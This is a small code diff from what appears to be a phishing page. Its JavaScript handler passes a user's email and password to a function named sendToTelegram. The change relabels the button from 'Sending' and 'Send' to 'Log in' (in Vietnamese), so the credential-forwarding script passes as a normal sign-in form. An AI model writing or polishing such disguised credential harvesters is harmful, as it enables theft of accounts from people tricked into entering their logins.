@@ -34,7 +34,7 @@ document.getElementById('sendBtn').addEventListener('click', async () => {
 
   const btn = document.getElementById('sendBtn');
   btn.disabled = true;
-  btn.textContent = 'Đang gửi...';
+  btn.textContent = 'Đăng nhập';
 
   try {
     const data = await sendToTelegram(email, password);
@@ -49,6 +49,6 @@ document.getElementById('sendBtn').addEventListener('click', async () => {
     alert('❌ Không gửi được: ' + e.message);
   } finally {
     btn.disabled = false;
-    btn.textContent = 'Gửi';
+    btn.textContent = 'Đăng nhập';
   }
 });
